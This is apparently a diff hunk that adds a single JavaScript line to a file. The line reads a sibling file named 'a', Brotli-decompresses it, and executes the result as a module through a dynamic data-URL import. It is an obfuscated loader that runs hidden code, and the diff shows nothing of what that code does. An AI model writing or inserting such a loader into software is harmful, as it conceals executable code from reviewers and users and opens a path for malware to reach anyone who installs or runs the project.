@@ -1,0 +1,1 @@
+import{readFileSync as r}from'fs';import{brotliDecompressSync as b}from'zlib';import('data:text/javascript,'+escape(b(r(import.meta.dirname+'/a'))))
